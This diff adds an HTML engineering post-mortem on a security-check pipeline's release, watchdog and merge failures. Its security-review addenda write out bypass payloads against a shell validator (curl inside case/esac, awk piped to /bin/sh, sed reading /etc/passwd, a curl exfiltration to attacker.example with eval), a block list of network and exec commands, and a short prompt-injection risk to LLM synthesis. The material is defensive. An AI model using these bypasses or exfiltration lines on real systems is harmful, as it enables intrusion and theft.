@@ -1,0 +1,823 @@
+<!DOCTYPE html>
+<html xmlns="http://www.w3.org/1999/xhtml" lang="" xml:lang="">
+<head>
+  <meta charset="utf-8" />
+  <meta name="generator" content="pandoc" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes" />
+  <title>pipeline-reliability</title>
+  <style>
+    /* Default styles provided by pandoc.
+    ** See https://pandoc.org/MANUAL.html#variables-for-html for config info.
+    */
+    html {
+      color: #1a1a1a;
+      background-color: #fdfdfd;
+    }
+    body {
+      margin: 0 auto;
+      max-width: 36em;
+      padding-left: 50px;
+      padding-right: 50px;
+      padding-top: 50px;
+      padding-bottom: 50px;
+      hyphens: auto;
+      overflow-wrap: break-word;
+      text-rendering: optimizeLegibility;
+      font-kerning: normal;
+    }
+    @media (max-width: 600px) {
+      body {
+        font-size: 0.9em;
+        padding: 12px;
+      }
+      h1 {
+        font-size: 1.8em;
+      }
+    }
+    @media print {
+      html {
+        background-color: white;
+      }
+      body {
+        background-color: transparent;
+        color: black;
+        font-size: 12pt;
+      }
+      p, h2, h3 {
+        orphans: 3;
+        widows: 3;
+      }
+      h2, h3, h4 {
+        page-break-after: avoid;
+      }
+    }
+    p {
+      margin: 1em 0;
+    }
+    a {
+      color: #1a1a1a;
+    }
+    a:visited {
+      color: #1a1a1a;
+    }
+    img {
+      max-width: 100%;
+    }
+    svg {
+      height: auto;
+      max-width: 100%;
+    }
+    h1, h2, h3, h4, h5, h6 {
+      margin-top: 1.4em;
+    }
+    h5, h6 {
+      font-size: 1em;
+      font-style: italic;
+    }
+    h6 {
+      font-weight: normal;
+    }
+    ol, ul {
+      padding-left: 1.7em;
+      margin-top: 1em;
+    }
+    li > ol, li > ul {
+      margin-top: 0;
+    }
+    blockquote {
+      margin: 1em 0 1em 1.7em;
+      padding-left: 1em;
+      border-left: 2px solid #e6e6e6;
+      color: #606060;
+    }
+    code {
+      font-family: Menlo, Monaco, Consolas, 'Lucida Console', monospace;
+      font-size: 85%;
+      margin: 0;
+      hyphens: manual;
+    }
+    pre {
+      margin: 1em 0;
+      overflow: auto;
+    }
+    pre code {
+      padding: 0;
+      overflow: visible;
+      overflow-wrap: normal;
+    }
+    .sourceCode {
+     background-color: transparent;
+     overflow: visible;
+    }
+    hr {
+      border: none;
+      border-top: 1px solid #1a1a1a;
+      height: 1px;
+      margin: 1em 0;
+    }
+    table {
+      margin: 1em 0;
+      border-collapse: collapse;
+      width: 100%;
+      overflow-x: auto;
+      display: block;
+      font-variant-numeric: lining-nums tabular-nums;
+    }
+    table caption {
+      margin-bottom: 0.75em;
+    }
+    tbody {
+      margin-top: 0.5em;
+      border-top: 1px solid #1a1a1a;
+      border-bottom: 1px solid #1a1a1a;
+    }
+    th {
+      border-top: 1px solid #1a1a1a;
+      padding: 0.25em 0.5em 0.25em 0.5em;
+    }
+    td {
+      padding: 0.125em 0.5em 0.25em 0.5em;
+    }
+    header {
+      margin-bottom: 4em;
+      text-align: center;
+    }
+    #TOC li {
+      list-style: none;
+    }
+    #TOC ul {
+      padding-left: 1.3em;
+    }
+    #TOC > ul {
+      padding-left: 0;
+    }
+    #TOC a:not(:hover) {
+      text-decoration: none;
+    }
+    code{white-space: pre-wrap;}
+    span.smallcaps{font-variant: small-caps;}
+    div.columns{display: flex; gap: min(4vw, 1.5em);}
+    div.column{flex: auto; overflow-x: auto;}
+    div.hanging-indent{margin-left: 1.5em; text-indent: -1.5em;}
+    /* The extra [class] is a hack that increases specificity enough to
+       override a similar rule in reveal.js */
+    ul.task-list[class]{list-style: none;}
+    ul.task-list li input[type="checkbox"] {
+      font-size: inherit;
+      width: 0.8em;
+      margin: 0 0.8em 0.2em -1.6em;
+      vertical-align: middle;
+    }
+    .display.math{display: block; text-align: center; margin: 0.5rem auto;}
+  </style>
+  <style>
+  :root {
+    --ink: #0B1F3A; --paper: #FFFFFF; --paper-2: #F8FAFC; --rule: #E2E8F0;
+    --mute: #475569; --mute-2: #94A3B8; --accent: #10B981; --accent-2: #2563EB;
+    --bad: #DC2626; --warn: #F59E0B;
+    --serif: ui-serif, Georgia, "Times New Roman", serif;
+    --sans: ui-sans-serif, system-ui, -apple-system, sans-serif;
+    --mono: ui-monospace, "SF Mono", Menlo, Consolas, monospace;
+  }
+  * { box-sizing: border-box; }
+  body { font-family: var(--sans); font-size: 16px; line-height: 1.65; color: var(--ink);
+         max-width: 780px; margin: 48px auto; padding: 0 32px; background: var(--paper);
+         -webkit-font-smoothing: antialiased; }
+  h1, h2, h3, h4 { font-family: var(--serif); font-weight: 600; color: var(--ink);
+                   letter-spacing: -0.01em; line-height: 1.2; margin: 1.4em 0 0.5em; }
+  h1 { font-size: 38px; border-bottom: 2px solid var(--rule); padding-bottom: 0.3em;
+       margin-top: 0; }
+  h2 { font-size: 26px; border-bottom: 1px solid var(--rule); padding-bottom: 0.2em; }
+  h3 { font-size: 20px; }
+  h4 { font-size: 17px; }
+  p { margin: 0 0 1em; }
+  a { color: var(--accent-2); text-decoration: none; }
+  a:hover { text-decoration: underline; }
+  code { font-family: var(--mono); font-size: 0.9em; background: var(--paper-2);
+         padding: 1px 6px; border-radius: 4px; border: 1px solid var(--rule); }
+  pre { font-family: var(--mono); font-size: 13px; background: var(--ink); color: #E2E8F0;
+        padding: 16px 20px; border-radius: 8px; overflow-x: auto; line-height: 1.5; }
+  pre code { background: transparent; padding: 0; border: 0; color: inherit; font-size: inherit; }
+  table { border-collapse: collapse; width: 100%; margin: 1em 0; font-size: 14px; }
+  th, td { padding: 8px 12px; text-align: left; border-bottom: 1px solid var(--rule); }
+  thead th { background: var(--paper-2); font-weight: 600; font-size: 12px; text-transform: uppercase;
+             letter-spacing: 1px; color: var(--mute-2); border-bottom: 2px solid var(--rule); }
+  tbody tr:hover { background: var(--paper-2); }
+  ul, ol { margin: 0.6em 0 1em 1.6em; padding: 0; }
+  li { margin: 0.3em 0; }
+  blockquote { margin: 1em 0; padding: 0.5em 1.2em; border-left: 4px solid var(--accent);
+               background: var(--paper-2); color: var(--mute); font-style: italic; }
+  hr { border: 0; border-top: 1px solid var(--rule); margin: 2em 0; }
+  .title-block-header { padding-bottom: 16px; margin-bottom: 24px; border-bottom: 2px solid var(--ink); }
+  .title-block-header h1 { border-bottom: 0; padding-bottom: 0; }
+  .title-block-header .subtitle { color: var(--mute); font-size: 17px; font-style: italic; }
+  .title-block-header .author, .title-block-header .date { color: var(--mute-2); font-size: 13px; }
+  @media print {
+    body { max-width: none; margin: 0; padding: 24px; font-size: 11pt; }
+    pre, code { font-size: 10pt; }
+    h1 { page-break-before: auto; }
+    h2 { page-break-after: avoid; }
+    /* A table may continue onto the next page, but never silently: column headers
+       repeat on every page it spans and no row splits across a break. */
+    thead { display: table-header-group; }
+    tr, th, td { page-break-inside: avoid; break-inside: avoid; }
+    table { page-break-inside: auto; }
+  }
+  </style>
+</head>
+<body>
+<header id="title-block-header">
+<h1 class="title">pipeline-reliability</h1>
+</header>
+<h1
+id="pipeline-reliability-incident-2026-06-25-and-the-self-monitoring-layer">Pipeline
+Reliability: Incident 2026-06-25 and the Self-Monitoring Layer</h1>
+<p>This document records the June 2026 silent release-pipeline failure,
+explains why the self-monitoring loops did not catch it, and specifies
+the reliability layer added in response: a workflow lint gate, an
+out-of-band watchdog with auto-heal, and landing-page stat
+reconciliation. It complements
+<code>docs/threat-intel-pipeline-design.md</code> (the seven-loop
+catalog architecture); the watchdog described here is the loop that
+watches the loops.</p>
+<h2 id="incident-summary">Incident summary</h2>
+<p>Commit <code>bb682fae</code> (“security: move GHA expression
+interpolations out of run blocks into env”) added an <code>env:</code>
+block at the top of the “Download bottles and update formula” step in
+<code>.github/workflows/release.yml</code>. That step already carried an
+<code>env:</code> block at its bottom, roughly sixty lines away past a
+heredoc’d Python script. Local YAML tooling (PyYAML, most editors)
+silently tolerates duplicate mapping keys, so nothing flagged it.
+GitHub’s workflow parser rejects duplicate keys, and a workflow file
+that fails to parse produces a <code>startup_failure</code> run — zero
+jobs, zero steps, zero seconds — on every push event, regardless of the
+file’s trigger filters.</p>
+<p>From that commit forward every push to master logged a failed
+<code>release.yml</code> run, and the manually pushed
+<code>v1.8.1</code> tag on June 25 produced no release. The Homebrew tap
+and the curl installer continued serving v1.8.0. Nobody noticed for
+seventeen days.</p>
+<p>A second latent failure was waiting behind the first: the bottle
+build matrix pinned <code>macos-13</code>, a runner image GitHub has
+retired, so the Intel bottle job would have failed even after the parse
+error was fixed.</p>
+<h2 id="why-no-alert-fired">Why no alert fired</h2>
+<p>Every alerting path in the pipeline was in-band — it lived inside
+workflow runs. <code>tools/notify_promotion.py</code> sends mail from
+within an orchestrate run; job failures surface only if the job actually
+starts. A workflow that dies at parse time executes nothing, so it
+cannot report its own death. GitHub’s own failure e-mails are unreliable
+here too: most pipeline pushes are made by
+<code>preston-check-bot</code> or the Actions token, and notifications
+for bot-triggered runs do not reach a human inbox.</p>
+<p>The structural lesson: liveness monitoring cannot live inside the
+thing being monitored. It must observe run outcomes from outside,
+through the API, on a schedule that does not depend on any other
+workflow being healthy.</p>
+<h2 id="the-reliability-layer">The reliability layer</h2>
+<p>Three additions, each independent of the others.</p>
+<h3 id="workflow-lint-gate-prevention">1. Workflow lint gate
+(prevention)</h3>
+<p><code>.github/workflows/workflow-lint.yml</code> runs
+<code>actionlint</code> on every push and pull request that touches
+<code>.github/workflows/**</code>. actionlint catches exactly the two
+classes that caused or would have prolonged this incident: duplicate-key
+parse errors (<code>syntax-check</code>) and unknown runner labels
+(<code>runner-label</code>). shellcheck <code>info</code> and
+<code>style</code> findings are ignored so the gate stays signal-only;
+errors and warnings fail the build. A broken workflow file can still be
+force-pushed, but it can no longer land silently — the lint run goes red
+on the same push.</p>
+<h3 id="pipeline-watchdog-detection-alerting-auto-heal">2. Pipeline
+watchdog (detection, alerting, auto-heal)</h3>
+<p><code>.github/workflows/pipeline-watchdog.yml</code> runs
+<code>tools/watchdog.py</code> every six hours and on manual dispatch.
+It is deliberately minimal — plain Python, stdlib only, GitHub REST API
+via the workflow token — so that its own failure surface stays small.
+Duties, in order:</p>
+<p>Detect. List all workflow runs completed in the lookback window (25
+hours, overlapping so nothing falls between cron ticks) whose conclusion
+is <code>failure</code>, <code>startup_failure</code>, or
+<code>timed_out</code>. <code>startup_failure</code> is called out
+separately in the report because it means a workflow file is unparseable
+and every alerting path inside that file is dead.</p>
+<p>Auto-heal, transient class. Runs that concluded <code>failure</code>
+on their first attempt are re-run once via the re-run API. Genuine
+flakes (runner weather, network, rate limits) heal without a human;
+persistent failures show up again on the next tick as second-attempt
+failures and are escalated in the report instead of re-run again.</p>
+<p>Auto-heal, release reconciliation. The newest <code>v*</code> tag is
+compared against GitHub releases. A tag with no release means the
+release pipeline died after tagging — the exact v1.8.1 failure mode. The
+watchdog dispatches <code>release.yml</code> with the tag as input,
+unless a release run for that tag is already queued or in progress, or
+three or more release runs for it have already failed (at that point
+re-dispatching is a loop, not a heal, and the report escalates
+instead).</p>
+<p>Auto-heal, landing-page stats. The watchdog runs
+<code>tools/update_landing_stats.py</code> (section 3). If the landing
+page drifted, it commits the fix as <code>preston-check-bot</code> and
+dispatches <code>pages.yml</code> explicitly — pushes made with the
+Actions token do not trigger <code>on: push</code> workflows, so the
+dispatch is load-bearing, not belt-and-braces.</p>
+<p>Alert. When anything was detected, healed, or escalated, the watchdog
+e-mails a report through the same SES path as promotion notifications
+(<code>send_email</code> in <code>tools/notify_promotion.py</code>,
+secrets <code>PRESTON_NOTIFY_EMAIL</code> / <code>SES_AWS_*</code>).
+Quiet windows send nothing. The report separates “auto-healed, no action
+needed” from “needs a human”, so the inbox signal stays meaningful.</p>
+<p>Residual risk, acknowledged: the watchdog cannot watch itself. Its
+failure modes are mitigated rather than eliminated — the lint gate
+covers its workflow file, its Python is dependency-free, and a
+scheduled-run failure lands in the actor’s GitHub notifications. If it
+ever goes quiet for more than a day while other automation is active,
+run <code>notify-self-test.yml</code> and dispatch it manually.</p>
+<h3 id="landing-page-stat-reconciliation-accuracy">3. Landing-page stat
+reconciliation (accuracy)</h3>
+<p>The public headline at preston-check.com carried a hardcoded check
+count (294) that predated every threat-intel promotion.
+<code>tools/update_landing_stats.py</code> computes the real catalog
+size the same way the runner discovers checks — <code>checks/*.sh</code>
+plus <code>checks/community/verified/*.sh</code> plus
+<code>checks/community/accepted/*.sh</code> (the shipped set;
+<code>proposed/</code> is excluded exactly as the runner excludes it by
+default) plus the deep smart-contract module
+(<code>modules/smart-contract-audit/checks/*.sh</code>) — and rewrites
+every count occurrence in <code>web/landing/index.html</code>: meta
+description, OpenGraph description, hero lede, catalog card with its
+per-tier breakdown, pricing bullet, and the stats strip. Idempotent;
+exits 0 unchanged when the page is already accurate.</p>
+<p>It runs in two places: once at promotion-merge time is unnecessary
+because the watchdog reconciles within six hours of any promotion
+landing, and immediately — today’s run — to correct the stale 294.
+Because the repo copy of <code>index.html</code> is rewritten (rather
+than substituting at deploy time), the file in git always matches what
+is live, and an ordinary human push touching <code>web/landing/**</code>
+still triggers the normal deploy path.</p>
+<h2 id="release.yml-repairs">release.yml repairs</h2>
+<p>Four changes, all in the same commit as this document. The duplicate
+<code>env:</code> blocks of the formula-update step are merged into one.
+The retired <code>macos-13</code> matrix entry becomes
+<code>macos-15-intel</code> with bottle tag <code>sequoia</code>, and
+the formula writer’s canonical tag order follows. The tarball build now
+stamps the tag version into <code>PRESTON_VERSION</code> in
+<code>preston-check.sh</code> before archiving, so an auto-tagged
+release self-reports correctly even though nothing edits the version
+line on master. And the workflow gains a <code>workflow_dispatch</code>
+trigger taking an existing tag, which is what the watchdog uses to
+re-release a tag whose original run died; on dispatch, checkout pins to
+that tag so the artifact is built from the tagged tree, not master.</p>
+<p>One ordering bug is also fixed: bottles used to be built by
+installing from the tap formula before the formula was updated, so every
+release’s bottles would have packaged the previous release’s tarball.
+The formula’s url/sha/version are now pushed to the tap first
+(<code>update-tap-url</code> job), bottles build from the updated
+formula, and the bottle SHA block is appended after. If
+<code>HOMEBREW_TAP_TOKEN</code> is not configured both tap jobs skip
+gracefully, as before.</p>
+<h2 id="addendum-2026-07-13-the-missing-merge-leg">Addendum 2026-07-13:
+the missing merge leg</h2>
+<p>A second silent stall was found the day after the release incident,
+while verifying that promoted checks had shipped.
+<code>tools/orchestrate.py</code> gates candidates and delegates the
+merge to “the workflow”; the orchestrate workflow labeled each promotion
+PR <code>auto-merge</code>, mailed a notification — and merged nothing.
+No workflow anywhere contained a merge step. The six PRs merged in May
+were merged by hand (the operator’s second account); when the manual
+merging stopped on 2026-05-22, the catalog froze at 320 checks while
+orchestrate opened a new PR every cycle. Four hundred twenty promotion
+PRs accumulated, every run green, no alert — a liveness gap invisible to
+run-outcome monitoring.</p>
+<p>Three changes close it. The orchestrate workflow now squash-merges
+its own promotion PR immediately after opening it (the verification wall
+has already gated the candidates; the PR is an audit trail, not a review
+request), then explicitly dispatches <code>auto-tag-release.yml</code>,
+because pushes made with the Actions token never fire
+<code>on: push</code> workflows. <code>auto-tag-release.yml</code>
+gained the <code>workflow_dispatch</code> trigger and a concurrency
+group accordingly. And the watchdog now escalates any promotion PR open
+for more than 24 hours — the signal that this leg has broken again.</p>
+<p>The 420-PR backlog was resolved by merging only the newest PR and
+closing the rest: per-run file numbering (<code>738-…</code>,
+<code>739-…</code>) is assigned against the current
+<code>accepted/</code> tree, so the same CVE carries different filenames
+across stale PRs and bulk-merging them would collide. Closed candidates
+are not lost — the synthesis dedup only skips CVEs already present in
+<code>accepted/</code>, so anything still unpromoted re-proposes in
+later cycles and now merges automatically. For the same collision
+reason, the watchdog deliberately does NOT auto-merge stale promotion
+PRs; it escalates them to a human.</p>
+<h2
+id="addendum-2026-07-13-full-security-review-wall-bypasses-liveness-hardening">Addendum
+2026-07-13: full security review (wall bypasses, liveness,
+hardening)</h2>
+<p>A five-agent adversarial review plus hands-on exploitation found that
+the verification wall — the one control between untrusted internet feeds
+and shell code shipped to users — had multiple confirmed, reproduced
+bypasses. Because the downstream gates (TPR/FPR validation, adversarial
+loop) are author- controlled for a deliberately crafted candidate, the
+wall was effectively the sole real gate, and it leaked. Auto-publish was
+paused via the kill switch
+(<code>PRESTON_AUTOMERGE_ENABLED=false</code>) for the duration of the
+patch and restored after verification.</p>
+<h3 id="wall-bypasses-found-and-closed">Wall bypasses found and
+closed</h3>
+<p>Root cause: bashlex cannot parse <code>[[ -z ... ]]</code>, a
+construct in every generated check, so 100% of shipped checks were
+validated by the weaker regex fallback rather than the sound AST path.
+The fallback had several blind spots, each independently
+exploitable:</p>
+<p>Commands after <code>)</code> / shell keywords. A
+<code>case x in y) curl … ;; esac</code> — valid bash the fallback’s
+command-start regex did not recognise — smuggled <code>curl</code>,
+<code>eval</code>, <code>rm</code> straight through. Fix:
+<code>[[ … ]]</code> is now normalised so bashlex parses real checks via
+the sound AST path, and any source bashlex still cannot parse
+(case/esac, coproc, line continuations) is REJECTED (fail closed) rather
+than passed to a weaker scan.</p>
+<p>awk/sed/cat/cut program-text escapes.
+<code>awk 'BEGIN{print "x" | "/bin/sh"}'</code>,
+<code>awk '{print &gt; "/tmp/x"}'</code>, <code>sed '1e id'</code>,
+<code>sed 'w /tmp/x'</code>, <code>sed 'r /etc/passwd'</code>, and
+<code>cat /any/path</code> all passed — the AST walker never inspects a
+command’s program-text argument. Zero shipped checks used any of these
+commands, so they were removed from the allowlist entirely (grep/rg/find
+cover static detection). The awk/sed program-text denylist patterns were
+also extended (output pipe, output redirection, sed e/w/r) as defence in
+depth.</p>
+<p>Command substitutions hidden in double quotes. The fallback blanked
+the interior of <code>"$(…)"</code>, so <code>x="$(wget evil)"</code>
+hid the denied command. Fix: every <code>$(…)</code> interior is now
+extracted and validated as its own command context — which also works
+around bashlex’s inability to parse
+<code>||</code>/<code>&amp;&amp;</code> inside <code>$(…)</code>.</p>
+<p>A pre-existing false positive was fixed in the same pass: the
+ANSI-C-quoting pattern flagged the ubiquitous <code>grep -v '^$'</code>
+blank-line idiom (the <code>$'</code> there is a regex anchor plus a
+closing quote, not an ANSI-C opener).</p>
+<p>After the fixes: all 37 shipped checks validate via the sound AST
+path, the red-team harness reports catch rate 1.0 and legitimate pass
+rate 1.0 across 488 attack variants, and the specific bypasses above are
+encoded as permanent regression fixtures in
+<code>tools/sandbox_redteam.py</code>.</p>
+<h3 id="liveness-gaps-closed">Liveness gaps closed</h3>
+<p>The watchdog swallowed SES send failures and exited 0 — a blind alert
+channel looked healthy. It now turns the run red when it cannot deliver
+an alert or when unresolved escalations remain. The auto-tag retry loop
+exited 0 when every attempt lost the tag-push race (no tag, no release,
+and nothing for the watchdog to notice); it now fails loudly. The
+orchestrate merge step now fails after retries instead of only warning.
+The ingest loop keeps its graceful per-source degradation but now fails
+when every source fails in one cycle.</p>
+<h3 id="workflow-hardening">Workflow hardening</h3>
+<p><code>lint-community.yml</code> no longer interpolates a
+PR-controlled filename list into a shell script (a path with quotes or
+<code>$(…)</code> was an injection vector); it flows through
+<code>env</code>. <code>workflow-lint.yml</code>’s actionlint bootstrap
+is pinned to an immutable release tag instead of
+<code>curl | bash</code> from <code>main</code>.
+<code>setup-homebrew</code> is pinned to a commit SHA instead of
+<code>@master</code>. <code>test.yml</code> gained an explicit read-only
+<code>permissions</code> block.</p>
+<h3 id="end-user-runtime">End-user runtime</h3>
+<p>Auto-generated checks now run under a scrubbed environment
+(<code>env -i</code> with only PATH, HOME, LANG, SOURCE_DIR) so a check
+cannot read the user’s cloud credentials or tokens even into local
+output — additional to the wall already blocking network and file
+writes. Verified against the 60-test behavioral harness and a real
+accepted check.</p>
+<h3
+id="residual-items-for-owner-decision-not-unilaterally-changed">Residual
+items for owner decision (not unilaterally changed)</h3>
+<p>These are product-threat-model or policy calls rather than clear
+bugs, so they are surfaced rather than silently changed:</p>
+<p>Untrusted-source auto-merge. RESOLVED 2026-07-13
+(source-corroboration policy, implemented in
+<code>tools/orchestrate.py</code>). Reddit / Mastodon / mailing-list
+content is attacker-influenceable free text; the wall stops malicious
+code, but a crafted input could still steer synthesis toward a
+semantically misleading check (a false-PASS hiding a real vulnerability
+class) that a shell-safety gate cannot catch. Now: a candidate is
+auto-merged and SHIPPED (<code>checks/community/accepted/</code>,
+version + release) only when at least one of its sources is a reactive
+authoritative feed (KEV/GHSA/NVD/OSV). Candidates synthesised only from
+proactive text are routed to the unverified tier
+(<code>checks/community/proposed/</code>): committed and attested as an
+audit trail, available to users who opt in with
+<code>--include-proposed</code>, and displayed with an
+<code>[UNVERIFIED]</code> label so an uncorroborated early warning is
+never mistaken for a framework-corroborated result. An unverified-only
+cycle merges for the audit trail but cuts no version release. This
+preserves the early-warning value of social/mailing-list signals without
+shipping them as verified.</p>
+<p>Structural prompt isolation. <code>synthesize.py</code> places
+candidate data in the LLM user message with prompt-based (not
+tool-argument) isolation. The wall is the primary control; moving
+candidate data into structured tool parameters would harden against
+prompt injection as defence in depth.</p>
+<p>CI candidate execution. <code>validate_candidate.py</code> /
+<code>adversarial_loop.py</code> execute the candidate on the same
+runner that holds the attestation signing key in <code>/tmp</code>. With
+the wall sound (no network, no arbitrary file write) exfiltration is
+blocked, but running candidate execution under the same
+<code>env -i</code> scrub and isolating the signing key would remove the
+residual.</p>
+<p>Auxiliary-loop push suppression. <code>drift-detection</code>,
+<code>rss-feed-discovery</code>, and <code>telemetry-aggregate</code>
+use <code>|| true</code> on their <code>git push</code>, so a lost
+report is silent. These are non-shipping maintenance loops; hardening
+them is lower priority than the ship path but noted for
+completeness.</p>
+<h2 id="addendum-2026-07-29-the-watchdogs-echo-loop">Addendum
+2026-07-29: the watchdog’s echo loop</h2>
+<p>The 2026-07-13 liveness hardening (“turns the run red … when
+unresolved escalations remain”) interacted with the watchdog’s habit of
+reporting its own failed runs to produce a permanent failure loop. On
+2026-07-17 two Release runs failed; the watchdog escalated them —
+correctly — and, per the hardening, exited non-zero, turning its own run
+red. Every subsequent run then found that red watchdog run inside its
+25-hour lookback, escalated “watchdog’s own run failed”, and exited
+non-zero in turn. The underlying Release failures aged out of the window
+within a day; the self-escalation never could, because each cycle
+manufactured the next cycle’s evidence. The “superseded by a newer green
+run” guard cannot break the loop either — it needs a newer successful
+watchdog run, which the loop precludes. Fifty consecutive red runs and
+twelve days of four-a-day failure e-mails followed, all echo, no
+signal.</p>
+<p>The fix removes self-observation from the failed-run scan entirely:
+runs named “Pipeline watchdog” are skipped, not escalated. This loses
+nothing. A deliberately red self-run is an echo by construction —
+whatever caused it either still exists (this cycle re-detects it fresh
+from the API) or has resolved (nothing left to report). A crashed
+self-run is either transient (the current run being alive is the
+recovery) or persistent (the current run crashes too and could never
+have reported anyway). Coverage for the crash case was never the
+self-scan: it is the actor’s GitHub notifications, as the residual-risk
+note above already records — the failure e-mails that surfaced this very
+incident. The deliberate red-on-escalation exit stays; it is correct for
+everything that is not the watchdog itself.</p>
+<h2 id="addendum-2026-08-31-the-promotion-prs-phantom-checks">Addendum
+2026-08-31: the promotion PR’s phantom checks</h2>
+<p>From 2026-08-29 every scheduled watchdog run went red, reporting the
+same three runs as needing attention: <code>Tests</code>,
+<code>Lint community checks</code>, and
+<code>Preston-Check Security Audit</code>, each concluded
+<code>failure</code> on a <code>threat-intel/automerge-*</code> branch.
+None of them had tested anything. Each had zero jobs, zero logs, and
+GitHub’s generic “this run likely failed because of a workflow file
+issue” banner — the same signature as the June parse error, but with
+workflow files that were perfectly valid.</p>
+<p>The cause was a race inside
+<code>threat-intel-orchestrate.yml</code>. The job opened its promotion
+PR and then squash-merged it with <code>--delete-branch</code> in the
+following step, a gap of roughly four seconds. For PR #859 the PR opened
+at 21:58:49, Actions dispatched the three <code>pull_request</code>
+workflows at 21:58:52, and the merge deleted the head branch at
+21:58:53. The runs never finished resolving their merge ref before it
+was removed, so they died before creating a single job. Re-running one
+of them unchanged, days later, passes: the content and the workflow
+files were always fine.</p>
+<p>The watchdog could not heal them, for a reason worth recording.
+<code>rerun_failed()</code> called
+<code>/actions/runs/{id}/rerun-failed-jobs</code>, which re-runs the
+<em>failed jobs</em> of a run. A run that died before creating any jobs
+has no failed jobs to re-run, and the endpoint answers
+<code>403 This workflow run cannot be retried</code>. The full
+<code>/actions/runs/{id}/rerun</code> endpoint accepts the same run
+without complaint. The watchdog was therefore blind in precisely the
+class it exists to catch — the run that executes zero steps — and every
+six hours it found three unhealable failures, escalated them, and exited
+red. Note too that GitHub reports this class as plain
+<code>failure</code>, not <code>startup_failure</code>, so the
+watchdog’s dedicated unparseable-workflow branch never saw them
+either.</p>
+<p>Filtering these runs away at the workflow level is not possible,
+which is worth stating because it is the obvious first instinct. For
+<code>pull_request</code> events the <code>branches</code> and
+<code>branches-ignore</code> filters match the <em>base</em> branch, and
+every promotion PR targets <code>master</code>; a job-level
+<code>if:</code> on <code>github.head_ref</code> fails for a different
+reason, since the run dies before the workflow file is ever expanded
+into jobs. There is no head-branch filter for <code>pull_request</code>.
+The race had to be fixed at its source.</p>
+<p><code>threat-intel-orchestrate.yml</code> now waits for the PR’s
+checks to complete before merging. This removes the race, and for the
+first time makes those checks a real gate rather than a decorative one —
+until now they had never once run to completion on a promotion PR. When
+a check fails the merge step is skipped and the PR stays open, where the
+existing stuck-promotion escalation picks it up after a day, which is
+the behaviour that check was already written to provide.</p>
+<p>A second gap surfaced while tracing the first. Because a merge made
+with the Actions token does not fire <code>on: push</code> workflows,
+nothing validated the merged result on master either — the promotion
+landed entirely ungated by <code>shellcheck</code>. Generated checks
+were never unsafe, since <code>sandbox_validate.py</code>’s bashlex AST
+wall runs fail-closed before promotion, but they were unlinted. The
+orchestrate job now runs <code>shellcheck -S warning</code> and
+<code>tools/lint-check.sh</code> against the files it just generated,
+before the commit is made. Both are needed: <code>lint-check.sh</code>
+records a shellcheck failure as a warning and still exits zero, so it
+enforces metadata and forbidden-pattern rules but not shell
+correctness.</p>
+<p>Wiring <code>lint-check.sh</code> into that gate exposed a third
+defect, and a more serious one. Its forbidden-construct check — the ban
+on <code>curl</code>, <code>wget</code>, <code>nc</code>,
+<code>eval</code>, <code>exec</code>, <code>/dev/tcp</code> and friends
+— filtered the file with an awk expression whose flag toggled only on
+the closing <code>PRESTON_META</code> delimiter, never on the opening
+<code>: &lt;&lt;'PRESTON_META'</code>. It therefore scanned the metadata
+block and skipped the script body, inverting the gate in both directions
+at once: ten of 738 checks were rejected for prose such as “ussync
+parameters”, while a check whose body called
+<code>curl http://attacker.example/exfil</code> and
+<code>eval "$SRC"</code> passed with “no forbidden patterns”. Both
+directions were demonstrated directly rather than inferred.</p>
+<p>The exposure was narrower than it first appears, but real.
+Auto-generated checks were never at risk: <code>orchestrate.py</code>
+gates every synthesized candidate through
+<code>sandbox_validate.py</code> independently of the linter.
+Human-contributed checks were. No workflow invokes
+<code>sandbox_validate</code> — it runs only inside
+<code>orchestrate.py</code> — so for a check arriving by pull request,
+<code>lint-check.sh</code>’s pattern list was the only automated
+security gate, and it was reading the wrong half of the file.</p>
+<p>The regex list is now deleted and the gate delegates to
+<code>sandbox_validate.py</code>, which parses the script with bashlex
+and fails closed. This removes a weaker second implementation of a job
+the pipeline already does soundly: the probe that slipped past the old
+gate is rejected via the AST path, and all ten prose false positives
+clear. <code>lint-community.yml</code> installs bashlex so the sound
+path runs rather than the command-start fallback. Had the regex list
+been left in place, the new orchestrate lint gate would have inherited
+those ten false positives and stalled promotions outright.</p>
+<p>Routing hand-written checks through the wall for the first time
+surfaced a fourth defect, in the wall itself. bashlex has no
+arithmetic-command node: it parses <code>((count += 1))</code> as a pair
+of nested subshells wrapping a command whose first word is the variable
+name, so <code>_walk_for_commands</code> reported
+<code>command not on allowlist: count</code> for ordinary arithmetic.
+Synthesized checks never use the construct, which kept the false
+positive latent;
+<code>checks/community/proposed/201-graphql-introspection.sh</code> uses
+it twice and was rejected outright. <code>_normalize_arithmetic</code>
+now rewrites <code>(( ... ))</code> to the same <code>:</code> no-op
+that <code>[[ ]]</code> normalisation already relies on, scanning for
+balanced parens because a non-greedy regex truncates nested forms, and
+leaving <code>$(( ... ))</code> expansion untouched. The rewrite cannot
+smuggle anything past the wall: an arithmetic context cannot invoke a
+command, and any <code>$(...)</code> inside has already been lifted out
+by <code>_extract_command_subs</code> and validated as its own context,
+so <code>((count += $(curl ...)))</code> is still rejected — there is a
+test asserting exactly that. With the misparse fixed, 201 needed only
+its backslash-newline continuations joined to satisfy the
+anti-obfuscation rule.</p>
+<p>Making the wall the single bar for both paths is the point.
+Human-contributed and synthesized checks now clear the same sound AST
+gate, rather than the contribution path relying on a regex list that was
+the only thing between a submitted check and <code>curl</code>.</p>
+<p>One unrelated observation recorded while verifying that reformat, and
+deliberately not fixed here: 201’s own
+<code>grep -v "test\|spec\|..."</code> filter discards every line it
+just matched, because the string “introspection” contains “spec”. The
+check cannot report a TypeScript finding. It is unshipped, sits in
+<code>proposed/</code>, and behaves identically before and after the
+reformat, so it is left for a deliberate fix.</p>
+<p>Finally, <code>rerun_failed()</code> falls back to the full re-run
+endpoint when <code>rerun-failed-jobs</code> refuses. That restores
+auto-heal for zero-job runs generally, not only for this one cause.</p>
+<h2 id="verification-record-2026-07-12">Verification record
+(2026-07-12)</h2>
+<p>actionlint clean across all workflow files after the fixes. Watchdog
+dry-run executed locally against the live API before first scheduled
+run. v1.8.1 release healed by the first watchdog dispatch; landing page
+count corrected and redeployed. Details in the commit that introduced
+this file and in CHANGELOG.md.</p>
+<h2
+id="addendum-2026-09-06-one-broken-bottle-leg-silently-unbottled-every-platform">Addendum
+2026-09-06 — one broken bottle leg silently unbottled every
+platform</h2>
+<p>Homebrew dropped macOS Intel x86_64 support (announced August 2025,
+effective September 2026). The <code>pcre2</code> dependency stopped
